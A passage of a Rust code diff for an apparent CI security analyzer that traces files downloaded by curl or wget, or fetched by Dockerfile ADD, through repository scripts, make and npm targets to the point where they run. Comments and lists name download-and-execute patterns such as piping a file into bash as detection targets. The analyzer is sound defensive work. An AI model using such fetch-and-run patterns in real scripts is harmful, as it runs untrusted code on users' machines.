@@ -14,19 +14,21 @@
 //! twice may be either version, and a function defined twice may be either one.
 
 use std::cell::Cell;
-use std::collections::{HashMap, HashSet};
+use std::collections::{BTreeSet, HashMap, HashSet};
 use std::sync::{Arc, LazyLock};
 
 use regex::Regex;
 
+use crate::repo::RepoView;
+
 use super::{
-    Cmd, MAX_DEPTH, Pipeline, SHELLS, View, Word, basename, inline_code, is_assignment, is_interp,
-    lex, looks_like_url, reads_program_from_stdin, view,
+    Cmd, MAX_DEPTH, Pipeline, SHELLS, ShellContext, View, Word, basename, inline_code,
+    is_assignment, is_interp, lex, looks_like_url, reads_program_from_stdin, view,
 };
 
 /// Commands evaluated per script before giving up. Real scripts stay far below this; the
 /// limit stops functions that call each other from multiplying without end.
-const MAX_COMMANDS: usize = 50_000;
+const MAX_COMMANDS: usize = 100_000;
 const MAX_CALLS: usize = 12;
 /// Longest variable value or path that is tracked.
 const MAX_VALUE: usize = 2_000;
@@ -44,6 +46,43 @@ struct Download {
     /// Others that may be in the same place: the other branch, or the file before this one
     /// replaced it.
     others: Vec<usize>,
+    origin: Origin,
+    /// Not a download but something known, which can be followed once it is run.
+    local: Option<Local>,
+}
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum Local {
+    /// A file of the repository that was copied or printed.
+    File(String),
+    /// Text that the script itself wrote, as in `echo "curl …" > x.sh`.
+    Text(String),
+}
+
+/// Where a command is, when that is not the script being analyzed.
+#[derive(Debug, Clone, Default)]
+struct Origin {
+    /// File and line.
+    place: Option<(String, usize)>,
+    /// The call that led out of the script being analyzed.
+    call: Option<Unit>,
+}
+
+/// Something of the repository that a script can run.
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum Unit {
+    Script(String),
+    Make(String),
+    Npm(String),
+}
+
+/// A repository file that was run.
+#[derive(Debug, Clone, PartialEq, Eq, PartialOrd, Ord)]
+pub enum Called {
+    /// By this interpreter, or directly when it is empty.
+    File { path: String, with: String },
+    /// A script of a `package.json`.
+    Npm { path: String, script: String },
 }
 
 /// How a download ends up as a running program.
@@ -64,7 +103,10 @@ struct Call {
 
 #[derive(Debug, Clone)]
 struct Used {
+    /// Found by putting two places together, not by one called file alone.
+    joined: bool,
     how: Use,
+    origin: Origin,
     line: usize,
     command: String,
 }
@@ -78,6 +120,9 @@ pub(super) struct DownloadRun {
     /// The command that runs or installs it.
     pub command: String,
     pub installed_only: bool,
+    /// File and line of the download and of the run, when they are in another file.
+    pub written_in: Option<(String, usize)>,
+    pub run_in: Option<(String, usize)>,
 }
 
 /// Downloads known so far. Pass the same value to several [`super::analyze_with`] calls to
@@ -96,6 +141,8 @@ pub struct Downloads {
     reported: HashSet<usize>,
     /// Variables written to `$GITHUB_ENV` for later steps.
     exported: HashMap<String, String>,
+    /// Files of the repository that were run.
+    pub called: BTreeSet<Called>,
 }
 
 impl Downloads {
@@ -107,6 +154,16 @@ impl Downloads {
         }
     }
 
+    /// The script just followed is in `file`, not in the one that continues.
+    pub fn written_in(&mut self, file: &str, first_line: usize, literal: bool) {
+        for d in self.list.iter_mut().filter(|d| d.origin.place.is_none()) {
+            if let Some(line) = d.line {
+                let line = first_line + if literal { line } else { 0 };
+                d.origin.place = Some((file.to_string(), line));
+            }
+        }
+    }
+
     /// A file fetched by something other than a shell command (`ADD` in a Dockerfile).
     pub fn saved(&mut self, url: &str, to: &str) {
         self.list.push(Download {
@@ -114,6 +171,8 @@ impl Downloads {
             line: None,
             written: usize::MAX,
             others: Vec::new(),
+            origin: Origin::default(),
+            local: None,
         });
         let id = self.list.len() - 1;
         let to = clean(to);
@@ -207,10 +266,18 @@ struct State {
     tainted: HashMap<String, usize>,
 }
 
+/// The body of a function, with the file it is written in.
+#[derive(Debug, Clone)]
+struct Function {
+    body: Arc<Vec<Pipeline>>,
+    file: Option<String>,
+    line: usize,
+}
+
 pub(super) struct Flow<'a> {
     known: &'a mut Downloads,
     st: State,
-    functions: HashMap<String, Vec<Arc<Vec<Pipeline>>>>,
+    functions: HashMap<String, Vec<Function>>,
     called: HashSet<String>,
     /// Inside a heredoc, which may be text rather than commands.
     quoted: bool,
@@ -222,11 +289,33 @@ pub(super) struct Flow<'a> {
     line: usize,
     /// Line the command being evaluated is written on.
     written: usize,
+    repo: Arc<RepoView>,
+    /// The repository file being followed, if any, the nesting level of its commands, and
+    /// the line before its first one.
+    file: Option<String>,
+    file_depth: usize,
+    first_line: usize,
+    /// The file the analyzed script is in.
+    home: String,
+    /// The call that led out of the analyzed script.
+    call: Option<Unit>,
+    /// Report what a called file does on its own, too.
+    everything: bool,
+    /// Commands that `trap` leaves for the end.
+    at_exit: Vec<String>,
+    /// The arguments of the script, when they are known.
+    args: Option<Vec<String>>,
+    /// Files and texts that were run, to be followed next.
+    run_next: Vec<Local>,
+    /// The output of the command being evaluated goes to another command.
+    piped: bool,
     uses: HashMap<usize, Used>,
     /// Calls already evaluated, with the amount of knowledge there was at the time. The
     /// same call can only find something new after more has been learned.
     memo: HashMap<Call, (usize, Option<usize>)>,
     learned: usize,
+    /// Where functions were defined.
+    defined: HashSet<(Option<String>, usize)>,
     seen_values: HashSet<(String, String)>,
 }
 
@@ -246,6 +335,22 @@ static OWN_REPOSITORY: LazyLock<Regex> = LazyLock::new(|| {
         r"\$GITHUB_REPOSITORY(?:\.wiki)?(?:\.git)?/?$"
     ))
     .expect("regex")
+});
+/// `$(dirname "$0")`, `${BASH_SOURCE[0]%/*}`
+static SCRIPT_DIR: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(concat!(
+        r#"\$\(\s*dirname\s+(?:--\s+)?"?\$(?:0|\{0\}|BASH_SOURCE|\{BASH_SOURCE(?:\[0\])?\})"?\s*\)"#,
+        r"|\$\{(?:0|BASH_SOURCE(?:\[0\])?)%/\*\}"
+    ))
+    .expect("regex")
+});
+static TOP_DIR: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r"\$\(\s*git\s+rev-parse\s+--show-toplevel[^)]*\)").expect("regex")
+});
+/// `$(cd DIR && pwd)`
+static CD_PWD: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(r#"\$\(\s*cd\s+(?:--\s+)?"?([^"&;()]*?)"?\s*(?:&?>+\s*/dev/null\s*)?&&\s*pwd(?:\s+-[LP])?\s*\)"#)
+        .expect("regex")
 });
 /// Arguments of build tools that are followed by what to run.
 const RUNS_NEXT: &[&str] = &[
@@ -273,6 +378,60 @@ static ONLY_VAR: LazyLock<Regex> =
 /// Programs that matter here and that a function of the same name must not hide.
 const REPLACEABLE: &[&str] = &[
     "curl", "wget", "git", "tar", "unzip", "chmod", "mv", "cp", "install", "eval", "source", "tee",
+];
+/// Commands that take a script as an argument without running it.
+const NOT_RUNNERS: &[&str] = &[
+    ":",
+    "true",
+    "false",
+    "unset",
+    "type",
+    "which",
+    "command",
+    "hash",
+    "trap",
+    "shellcheck",
+    "shfmt",
+    "cat",
+    "ls",
+    "grep",
+    "rg",
+    "git",
+    "rm",
+    "test",
+    "echo",
+    "printf",
+    "diff",
+    "cmp",
+    "sed",
+    "awk",
+    "head",
+    "tail",
+    "zip",
+    "touch",
+    "wc",
+    "file",
+    "stat",
+    "scp",
+    "dos2unix",
+    "sha256sum",
+    "shasum",
+    "md5sum",
+    "basename",
+    "dirname",
+    "realpath",
+    "readlink",
+    "cp",
+    "mv",
+    "ln",
+    "chown",
+    "bats",
+    "[",
+    "[[",
+    "gh",
+    "jq",
+    "tee",
+    "export",
 ];
 /// What can follow a value in `[[ … ]]`.
 const TEST_OPERATORS: &[&str] = &[
@@ -305,18 +464,33 @@ const BUILD_TOOLS: &[&str] = &[
 ];
 
 impl<'a> Flow<'a> {
-    pub(super) fn new(known: &'a mut Downloads, env: &HashMap<String, String>) -> Self {
+    pub(super) fn new(known: &'a mut Downloads, ctx: &ShellContext) -> Self {
         known.new_script();
         let mut vars: HashMap<String, Vec<String>> = HashMap::new();
-        for (name, value) in env.iter().chain(&known.exported) {
+        for (name, value) in ctx.env.iter().chain(&known.exported) {
+            if value.contains("${{") {
+                continue;
+            }
             vars.entry(name.clone()).or_default().push(value.clone());
         }
         Flow {
             known,
             st: State {
                 vars,
+                cwd: ctx.cwd.clone(),
                 ..Default::default()
             },
+            repo: ctx.repo.clone(),
+            file: None,
+            file_depth: 0,
+            first_line: 0,
+            home: ctx.file.clone(),
+            call: None,
+            everything: false,
+            at_exit: Vec::new(),
+            args: None,
+            run_next: Vec::new(),
+            piped: false,
             functions: HashMap::new(),
             called: HashSet::new(),
             quoted: false,
@@ -327,6 +501,7 @@ impl<'a> Flow<'a> {
             uses: HashMap::new(),
             memo: HashMap::new(),
             learned: 0,
+            defined: HashSet::new(),
             seen_values: HashSet::new(),
         }
     }
@@ -334,7 +509,11 @@ impl<'a> Flow<'a> {
     /// Follow one script. Returns the downloads it runs, and whether it was followed to
     /// the end.
     pub(super) fn run(mut self, script: &str) -> (Vec<DownloadRun>, bool) {
-        self.script(script, 0, None);
+        let args = self.args.take();
+        self.script_with(script, args.as_deref(), 0, None);
+        for code in std::mem::take(&mut self.at_exit) {
+            self.script(&code, 1, None);
+        }
         // Functions that are only called from another file still run what they download.
         let mut rest: Vec<_> = self
             .functions
@@ -343,14 +522,21 @@ impl<'a> Flow<'a> {
             .map(|(name, bodies)| (name.clone(), bodies.clone()))
             .collect();
         rest.sort_by(|a, b| a.0.cmp(&b.0));
-        for body in rest.iter().flat_map(|(_, bodies)| bodies) {
-            self.list(body, 0, None);
+        for f in rest.iter().flat_map(|(_, bodies)| bodies) {
+            self.file.clone_from(&f.file);
+            self.list(&f.body, 0, None);
         }
-        let mut uses: Vec<_> = self.uses.into_iter().collect();
+        let mut uses: Vec<_> = std::mem::take(&mut self.uses).into_iter().collect();
         // The most recent value of an address comes before its alternatives.
         uses.sort_by_key(|(id, u)| (u.line, std::cmp::Reverse(*id)));
         let mut out = Vec::new();
         for (id, used) in uses {
+            let d = &self.known.list[id];
+            // What a called file does on its own is reported for that file. That includes
+            // running what an earlier call of it left behind.
+            if !self.everything && self.alone(&used.origin.call, &d.url) {
+                continue;
+            }
             if !self.known.reported.insert(id) {
                 continue;
             }
@@ -361,6 +547,8 @@ impl<'a> Flow<'a> {
                 written: d.written,
                 command: used.command,
                 installed_only: used.how == Use::Installed,
+                written_in: d.origin.place.clone(),
+                run_in: used.origin.place.clone(),
             });
         }
         (out, self.budget.get() > 0)
@@ -380,10 +568,24 @@ impl<'a> Flow<'a> {
     }
 
     fn script(&mut self, text: &str, depth: usize, stdin: Option<usize>) -> Option<usize> {
+        self.script_with(text, None, depth, stdin)
+    }
+
+    /// `given`: the arguments of the script, when it is called with a known set.
+    fn script_with(
+        &mut self,
+        text: &str,
+        given: Option<&[String]>,
+        depth: usize,
+        stdin: Option<usize>,
+    ) -> Option<usize> {
         if depth > MAX_DEPTH || self.budget.get() == 0 {
             return None;
         }
-        let (pls, _, heredocs) = lex(text);
+        let (mut pls, _, heredocs) = lex(text);
+        if let Some(given) = given {
+            pls = pls.iter().map(|p| bind(p, given)).collect();
+        }
         let out = self.list(&pls, depth, stdin);
         // Heredoc bodies are usually scripts written to a file or fed to a shell.
         let mut bodies: Vec<_> = heredocs.into_iter().collect();
@@ -411,14 +613,22 @@ impl<'a> Flow<'a> {
                     return out;
                 }
                 self.spend(0);
-                if depth == 0 {
-                    self.written = cmd.line;
+                if depth == self.file_depth {
+                    self.written = self.first_line + cmd.line;
                     if self.calls.is_empty() {
                         self.line = cmd.line;
                     }
                 }
                 let fed = if i == 0 { stdin } else { pipe };
+                self.piped = i + 1 < pl.elems.len();
                 pipe = self.cmd(cmd, depth, fed);
+                // Parts of a file come in the order they were written.
+                for local in std::mem::take(&mut self.run_next).into_iter().rev() {
+                    match local {
+                        Local::File(p) => self.repo_script(&p, "sh", &[], false, depth, None),
+                        Local::Text(t) => self.script(&t, depth + 1, None),
+                    };
+                }
             }
             out = pipe.or(out);
         }
@@ -460,8 +670,17 @@ impl<'a> Flow<'a> {
         if let Some(group) = &cmd.group {
             if let Some(name) = &cmd.function {
                 let bodies = self.functions.entry(name.clone()).or_default();
-                bodies.push(Arc::new(group.clone()));
-                self.learned += 1;
+                let (file, line) = (self.file.clone(), self.first_line + cmd.line);
+                if !bodies.iter().any(|f| f.file == file && f.line == line) {
+                    bodies.push(Function {
+                        body: Arc::new(group.clone()),
+                        file,
+                        line,
+                    });
+                    if self.defined.insert((self.file.clone(), line)) {
+                        self.learned += 1;
+                    }
+                }
                 return None;
             }
             let cwd = self.st.cwd.clone();
@@ -547,7 +766,9 @@ impl<'a> Flow<'a> {
         let raw = v.raw_name;
         let shown = shown_words(cmd);
         // In `[[ -z $V || $V == null ]]` or the text of a heredoc, `$V` is not a command.
-        let value = self.quoted || args.first().is_some_and(|a| TEST_OPERATORS.contains(a));
+        let value = self.quoted
+            || args.first().is_some_and(|a| TEST_OPERATORS.contains(a))
+            || args.last() == Some(&"]]");
         if let Some(inner) = raw.strip_prefix("$(").and_then(|r| r.strip_suffix(')')) {
             let id = self.mentions(inner, depth).filter(|_| !value);
             // In a makefile `$(TOOL)` is a variable, and `curl -o $(TOOL)` a file.
@@ -570,8 +791,21 @@ impl<'a> Flow<'a> {
         // Not the text of a config file in a heredoc, such as `[host."https://…"]`.
         let path = name_text.contains('/') || self.known.files.contains_key(&name_text);
         let data = name_text.contains("://") || name_text.starts_with('[');
-        if path && !data && self.taint_of_path(raw).is_some() {
-            self.use_path(raw, Use::Run, &shown);
+        if path && !data {
+            if self.taint_of_path(raw).is_some() {
+                self.use_path(raw, Use::Run, &shown);
+                return None;
+            }
+            if let Some(file) = self.repo_file(raw) {
+                return self.repo_script(&file, "", &args, false, depth, stdin);
+            }
+        }
+        // `install ci/x.sh /usr/local/bin/x; x`
+        if !path
+            && let Some(id) = self.known.by_name.get(&name_text).copied()
+            && self.known.list[id].local.is_some()
+        {
+            self.mark(id, Use::Run, &shown);
             return None;
         }
         let name = basename(&name_text);
@@ -718,9 +952,25 @@ impl<'a> Flow<'a> {
                 }
                 return None;
             }
+            "trap" => {
+                self.at_exit.extend(args.first().map(|a| a.to_string()));
+                return None;
+            }
             "echo" | "printf" => {
                 let id = args.iter().find_map(|a| self.whole_var(a));
-                return id.or_else(|| sub_content.iter().flatten().next().copied());
+                let id = id.or_else(|| sub_content.iter().flatten().next().copied());
+                let kept = self.piped || cmd.redirects.iter().any(|r| r.writes_stdout());
+                if id.is_none() && kept {
+                    let words = args
+                        .iter()
+                        .filter(|a| !matches!(**a, "-e" | "-n" | "%s\\n"));
+                    let text = words.copied().collect::<Vec<_>>();
+                    // `printf '%s\\n' a b` writes a line for each.
+                    let text = text.join(if name == "printf" { "\n" } else { " " });
+                    let text = text.replace("\\n", "\n");
+                    return (text.contains(' ')).then(|| self.local(Local::Text(text)));
+                }
+                return id;
             }
             _ => {}
         }
@@ -753,6 +1003,11 @@ impl<'a> Flow<'a> {
                     Some(id) => self.mark(id, Use::Run, &shown),
                     None => self.use_path(args[i], Use::Run, &shown),
                 }
+                if let Some(file) = self.repo_file(args[i]) {
+                    let source = !is_interp(&name);
+                    let with = if source { "sh" } else { &name };
+                    return self.repo_script(&file, with, &args[i + 1..], source, depth, stdin);
+                }
             }
             return None;
         }
@@ -761,6 +1016,7 @@ impl<'a> Flow<'a> {
             if let Some(id) = self.known.lookup(&self.st.cwd) {
                 self.mark(id, Use::Run, &shown);
             }
+            self.repo_commands(&name, &args, depth);
             // `make -C DIR`, `go run ./DIR/cmd`, `pip install ./DIR`; other arguments are
             // usually data.
             let mut installing = false;
@@ -777,6 +1033,19 @@ impl<'a> Flow<'a> {
             return None;
         }
 
+        // `xvfb-run ./test.sh`, `docker exec build /work/ci/run.sh`
+        if !NOT_RUNNERS.contains(&name.as_str()) {
+            let script = args.iter().position(|a| {
+                let a = a.trim_start_matches("./");
+                a.ends_with(".sh") || a.ends_with(".bash")
+            });
+            if let Some(i) = script
+                && let Some(file) = self.repo_file(args[i])
+            {
+                self.repo_script(&file, "", &args[i + 1..], false, depth, stdin);
+            }
+        }
+
         // Anything else passes its input on, possibly changed.
         if DIGESTS.contains(&name.as_str()) {
             return None;
@@ -785,9 +1054,274 @@ impl<'a> Flow<'a> {
             return args
                 .iter()
                 .filter(|a| !a.starts_with('-'))
-                .find_map(|a| self.taint_of_path(a));
+                .find_map(|a| self.taint_of_path(a).or_else(|| self.repo_content(a)));
         }
         stdin
+    }
+
+    // -- files of the repository --------------------------------------------------------------
+
+    /// The directory of the file whose commands are being evaluated.
+    fn here(&self) -> &str {
+        let file = self.file.as_ref().unwrap_or(&self.home);
+        file.rsplit_once('/').map_or("", |(d, _)| d)
+    }
+
+    fn repo_file(&self, text: &str) -> Option<String> {
+        self.spend(0);
+        let paths = self.paths(text);
+        let mut found = paths
+            .iter()
+            .rev()
+            .filter_map(|p| self.repo.resolve(p, self.here()));
+        found.next().map(str::to_string)
+    }
+
+    /// `cat scripts/x.txt | bash` and `cp scripts/x.txt y; bash y` run a repository file
+    /// without naming it. Follow its content like a download.
+    fn repo_content(&mut self, text: &str) -> Option<usize> {
+        let path = self.repo_file(text)?;
+        Some(self.local(Local::File(path)))
+    }
+
+    fn local(&mut self, local: Local) -> usize {
+        self.spend(self.known.list.len());
+        let same = |d: &Download| d.local.as_ref() == Some(&local);
+        if let Some(id) = self.known.list.iter().position(same) {
+            return id;
+        }
+        self.known.list.push(Download {
+            url: None,
+            line: None,
+            written: usize::MAX,
+            others: Vec::new(),
+            origin: Origin::default(),
+            local: Some(local),
+        });
+        self.known.list.len() - 1
+    }
+
+    /// Continue in a script of the repository. `source`: in this shell, not a new one.
+    fn repo_script(
+        &mut self,
+        path: &str,
+        with: &str,
+        args: &[&str],
+        source: bool,
+        depth: usize,
+        stdin: Option<usize>,
+    ) -> Option<usize> {
+        self.known.called.insert(Called::File {
+            path: path.to_string(),
+            with: with.to_string(),
+        });
+        let repo = self.repo.clone();
+        let text = repo.get(path)?;
+        let other = text.lines().next().is_some_and(|l| l.starts_with("#!"))
+            || path.rsplit('/').next().is_some_and(|n| n.contains('.'));
+        if !(SHELLS.contains(&with) || with.is_empty() && (!other || super::is_shell(path, text))) {
+            return None;
+        }
+        let given: Vec<String> = args.iter().map(|a| self.expand(a)).collect();
+        // A sourced script without arguments sees those of its caller.
+        let given = (!source || !given.is_empty()).then_some(given);
+        let unit = Unit::Script(path.to_string());
+        let commands = [(1, text.to_string())];
+        self.enter(path, unit, given, &commands, source, depth, stdin)
+    }
+
+    /// `make tools`, `npm run build`: continue in the commands behind the name.
+    fn repo_commands(&mut self, name: &str, args: &[&str], depth: usize) {
+        let repo = self.repo.clone();
+        let value = |flags: &[&str]| {
+            args.iter().enumerate().find_map(|(i, a)| {
+                let joined = flags.iter().find_map(|f| a.strip_prefix(f));
+                match joined {
+                    Some("") => args.get(i + 1).copied(),
+                    Some(v) => Some(v.trim_start_matches('=')),
+                    None => None,
+                }
+            })
+        };
+        match name {
+            "make" | "gmake" => {
+                let dir = value(&["--directory", "-C"]).unwrap_or(".");
+                let file = value(&["--makefile", "--file", "-f"]);
+                let mut variables = HashMap::new();
+                let mut targets = Vec::new();
+                for a in args {
+                    match a.split_once('=') {
+                        Some((k, v)) if !a.starts_with('-') => {
+                            variables.insert(k.to_string(), self.expand(v));
+                        }
+                        _ if a.starts_with('-') || *a == dir || Some(*a) == file => {}
+                        _ => targets.push(*a),
+                    }
+                }
+                let dir = self.path(dir);
+                if let Some((path, found)) = repo.make(&dir, file, &targets, &variables) {
+                    let cwd = std::mem::replace(&mut self.st.cwd, dir);
+                    self.enter(
+                        path,
+                        Unit::Make(path.into()),
+                        None,
+                        &found,
+                        false,
+                        depth,
+                        None,
+                    );
+                    self.st.cwd = cwd;
+                }
+            }
+            "npm" | "pnpm" | "yarn" | "bun" => {
+                let mut words = args.iter().filter(|a| !a.starts_with('-'));
+                let script = match words.next() {
+                    Some(&("run" | "run-script")) => words.next(),
+                    Some(s) if name != "npm" || matches!(*s, "test" | "start" | "stop") => Some(s),
+                    _ => None,
+                };
+                let Some(script) = script else { return };
+                let dir = value(&["--prefix", "--cwd", "--dir", "-C"]).unwrap_or(".");
+                let dir = self.path(dir);
+                if let Some((path, found)) = repo.npm_script(&dir, script) {
+                    self.known.called.insert(Called::Npm {
+                        path: path.to_string(),
+                        script: script.to_string(),
+                    });
+                    let home = path.rsplit_once('/').map_or("", |(d, _)| d).to_string();
+                    let cwd = std::mem::replace(&mut self.st.cwd, home);
+                    self.enter(
+                        path,
+                        Unit::Npm(path.into()),
+                        None,
+                        &found,
+                        false,
+                        depth,
+                        None,
+                    );
+                    self.st.cwd = cwd;
+                }
+            }
+            _ => {}
+        }
+    }
+
+    /// Evaluate commands of another file, each group in its own shell unless `source`.
+    #[allow(clippy::too_many_arguments)]
+    fn enter(
+        &mut self,
+        path: &str,
+        unit: Unit,
+        given: Option<Vec<String>>,
+        commands: &[(usize, String)],
+        source: bool,
+        depth: usize,
+        stdin: Option<usize>,
+    ) -> Option<usize> {
+        let name = format!("{unit:?} {path}");
+        let key = Call {
+            function: format!("{name} {}", commands.first().map_or(0, |c| c.0)),
+            args: given.clone().unwrap_or_default(),
+            cwd: self.st.cwd.clone(),
+            stdin,
+        };
+        let learned = self.learned;
+        // Sourcing a file again can reset variables, which matters only close to the top.
+        let nested = !source || self.calls.len() > 2;
+        let same = self.memo.get(&key).filter(|(before, _)| *before == learned);
+        if let Some((_, out)) = same.filter(|_| nested) {
+            return *out;
+        }
+        let recursive = self.calls.iter().filter(|c| **c == name).count() > 1;
+        if recursive || self.calls.len() >= MAX_CALLS || depth >= MAX_DEPTH {
+            return None;
+        }
+        self.spend(commands.iter().map(|(_, c)| c.len()).sum());
+        let saved = (!source).then(|| (self.save(), std::mem::take(&mut self.functions)));
+        let outer = (
+            self.file.replace(path.to_string()),
+            std::mem::replace(&mut self.file_depth, depth + 1),
+            self.first_line,
+            self.written,
+        );
+        let first = self.call.is_none();
+        if first {
+            self.call = Some(unit);
+        }
+        self.calls.push(name);
+        let mut out = None;
+        for (line, text) in commands {
+            self.first_line = line.saturating_sub(1);
+            let cwd = self.st.cwd.clone();
+            out = self
+                .script_with(text, given.as_deref(), depth + 1, stdin)
+                .or(out);
+            if !source {
+                self.st.cwd = cwd;
+            }
+        }
+        self.calls.pop();
+        if first {
+            self.call = None;
+        }
+        (self.file, self.file_depth, self.first_line, self.written) = outer;
+        if let Some((state, functions)) = saved {
+            self.st = state;
+            self.functions = functions;
+        }
+        self.memo.insert(key, (learned, out));
+        out
+    }
+
+    fn origin(&self) -> Origin {
+        Origin {
+            place: self.file.clone().map(|f| (f, self.written + 1)),
+            call: self.call.clone(),
+        }
+    }
+
+    /// Does this called file download and run `url` whoever calls it?
+    fn alone(&self, call: &Option<Unit>, url: &Option<String>) -> bool {
+        let found = |key: &str, commands: &dyn Fn() -> Vec<String>, file: &str| {
+            self.repo.remember(key, || {
+                let ctx = ShellContext::in_file(&self.repo, file);
+                let mut known = Downloads::default();
+                let mut urls = HashSet::new();
+                // With unknown arguments, and without any, when defaults apply.
+                for args in [None, Some(Vec::new())] {
+                    known.reported.clear();
+                    for text in commands() {
+                        let mut flow = Flow::new(&mut known, &ctx);
+                        flow.everything = true;
+                        flow.args.clone_from(&args);
+                        urls.extend(flow.run(&text).0.into_iter().filter_map(|r| r.url));
+                    }
+                }
+                urls
+            })
+        };
+        let urls = match call {
+            Some(Unit::Script(p)) => {
+                let text = || vec![self.repo.get(p).unwrap_or_default().to_string()];
+                found(p, &text, p)
+            }
+            Some(Unit::Make(p)) => {
+                let recipes = || {
+                    let text = self.repo.get(p).unwrap_or_default();
+                    let (rules, _) = crate::analyzers::hooks::make_rules(text, &HashMap::new());
+                    let all = rules.into_iter().flat_map(|r| r.recipes);
+                    all.map(|(_, c)| c).collect()
+                };
+                found(p, &recipes, p)
+            }
+            Some(Unit::Npm(p)) => found(p, &|| self.repo.npm_commands(p), p),
+            None => return false,
+        };
+        // The same place with another version or platform is still what the file does.
+        let site = super::site;
+        url.as_ref().is_some_and(|u| {
+            urls.contains(u) || site(u).is_some_and(|s| urls.iter().any(|o| site(o) == Some(s)))
+        })
     }
 
     // -- functions and variables ----------------------------------------------------------
@@ -795,7 +1329,7 @@ impl<'a> Flow<'a> {
     fn call(
         &mut self,
         name: &str,
-        bodies: &[Arc<Vec<Pipeline>>],
+        bodies: &[Function],
         args: &[&str],
         depth: usize,
         stdin: Option<usize>,
@@ -820,13 +1354,16 @@ impl<'a> Flow<'a> {
         }
         self.calls.push(name.to_string());
         let mut out = None;
-        for body in bodies {
-            self.spend(body.iter().map(|p| p.end.saturating_sub(p.start)).sum());
+        for f in bodies {
+            self.spend(f.body.iter().map(|p| p.end.saturating_sub(p.start)).sum());
             if self.budget.get() == 0 {
                 break;
             }
-            let bound: Vec<Pipeline> = body.iter().map(|p| bind(p, &given)).collect();
+            let bound: Vec<Pipeline> = f.body.iter().map(|p| bind(p, &given)).collect();
+            let file = std::mem::replace(&mut self.file, f.file.clone());
+            let file_depth = std::mem::replace(&mut self.file_depth, depth);
             out = self.list(&bound, depth, stdin).or(out);
+            (self.file, self.file_depth) = (file, file_depth);
         }
         self.calls.pop();
         self.memo.insert(key, (learned, out));
@@ -846,6 +1383,7 @@ impl<'a> Flow<'a> {
         let Some((name, value)) = w.text.split_once('=') else {
             return;
         };
+        let appends = name.ends_with('+');
         let name = name.trim_end_matches('+').to_string();
         if name == "PATH" {
             for dir in value.split(':') {
@@ -870,17 +1408,27 @@ impl<'a> Flow<'a> {
                     self.learned += 1;
                 }
             }
-            None if conditional => {}
+            None if conditional || appends => {}
             None => {
                 self.st.tainted.remove(&name);
             }
         }
-        let mut new = if w.subs.is_empty() {
-            self.expansions(value)
+        let dir = self.known_dirs(value);
+        let mut new = if w.subs.is_empty() || !dir.contains(['(', '`']) {
+            self.expansions(&dir)
         } else {
             // Unknown until run time: the variable stands for itself.
             vec![format!("${name}")]
         };
+        if appends {
+            let unknown = [format!("${name}")];
+            let old = self.st.vars.get(&name).map_or(&unknown[..], Vec::as_slice);
+            let joined = old
+                .iter()
+                .flat_map(|o| new.iter().map(move |n| format!("{o}{n}")));
+            new = joined.filter(|v| v.len() <= MAX_VALUE).collect();
+            new.drain(..new.len().saturating_sub(MAX_VALUES));
+        }
         for v in &new {
             if self.seen_values.insert((name.clone(), v.clone())) {
                 self.learned += 1;
@@ -898,6 +1446,19 @@ impl<'a> Flow<'a> {
     /// written, so that the same path always has the same spelling.
     fn expand(&self, text: &str) -> String {
         self.expand_with(text, None)
+    }
+
+    /// Replace the usual ways to write the directory of the script or the top of the
+    /// repository.
+    fn known_dirs<'t>(&self, text: &'t str) -> std::borrow::Cow<'t, str> {
+        let hints = ["dirname", "%/*", "--show-toplevel"];
+        if !hints.iter().any(|h| text.contains(h)) {
+            return text.into();
+        }
+        let here = format!("$GITHUB_WORKSPACE/{}", self.here());
+        let text = SCRIPT_DIR.replace_all(text, regex::NoExpand(here.trim_end_matches('/')));
+        let text = TOP_DIR.replace_all(&text, regex::NoExpand("$GITHUB_WORKSPACE"));
+        CD_PWD.replace_all(&text, "$1").into_owned().into()
     }
 
     /// Every value this text can have, the most recent last. One variable at a time takes
@@ -927,6 +1488,7 @@ impl<'a> Flow<'a> {
         if text.len() > 4 * MAX_VALUE {
             return String::new();
         }
+        let text = &self.known_dirs(text);
         PARAM
             .replace_all(text, |c: &regex::Captures| {
                 let name = c.get(1).or(c.get(4)).map_or("", |m| m.as_str());
@@ -971,7 +1533,9 @@ impl<'a> Flow<'a> {
 
     fn locate(&self, p: &str) -> String {
         let p = p.trim_end_matches('/');
+        let home = self.home.rsplit_once('/').map_or("", |(d, _)| d);
         for (name, dir) in [
+            ("$GITHUB_ACTION_PATH", home),
             ("$PWD", self.st.cwd.as_str()),
             ("$(pwd)", self.st.cwd.as_str()),
             ("$GITHUB_WORKSPACE", ""),
@@ -1091,8 +1655,14 @@ impl<'a> Flow<'a> {
         self.known.list.push(Download {
             url,
             line,
-            written: self.written,
+            written: if self.file.is_none() {
+                self.written
+            } else {
+                usize::MAX
+            },
             others: Vec::new(),
+            origin: self.origin(),
+            local: None,
         });
         self.known.list.len() - 1
     }
@@ -1340,7 +1910,7 @@ impl<'a> Flow<'a> {
         };
         let dst_path = self.path(dst);
         for src in paths {
-            let Some(id) = self.taint_of_path(src) else {
+            let Some(id) = self.taint_of_path(src).or_else(|| self.repo_content(src)) else {
                 continue;
             };
             let src_path = self.path(src);
@@ -1508,12 +2078,27 @@ impl<'a> Flow<'a> {
 
     fn mark(&mut self, id: usize, how: Use, shown: &str) {
         let mut todo = vec![id];
+        let mut files = HashSet::new();
         while let Some(id) = todo.pop() {
-            if self.uses.get(&id).is_some_and(|u| u.how >= how) {
+            let d = &self.known.list[id];
+            if let Some(local) = &d.local {
+                if files.insert(id) {
+                    if how == Use::Run && !self.run_next.contains(local) {
+                        self.run_next.push(local.clone());
+                    }
+                    todo.extend(&d.others);
+                }
+                continue;
+            }
+            let joined = d.origin.call.is_none() || d.origin.call != self.call;
+            let known = self.uses.get(&id).map(|u| (u.joined, u.how));
+            if known.is_some_and(|k| k >= (joined, how)) {
                 continue;
             }
             let used = Used {
+                joined,
                 how,
+                origin: self.origin(),
                 line: self.line,
                 command: shown.to_string(),
             };
@@ -1636,10 +2221,14 @@ fn bind(pl: &Pipeline, given: &[String]) -> Pipeline {
                         stdin_text: r.stdin_text.as_deref().map(fill),
                     })
                     .collect(),
-                group: c
-                    .group
-                    .as_ref()
-                    .map(|g| g.iter().map(|p| bind(p, given)).collect()),
+                group: match &c.function {
+                    // `$1` in a function is the function's own argument.
+                    Some(_) => c.group.clone(),
+                    None => c
+                        .group
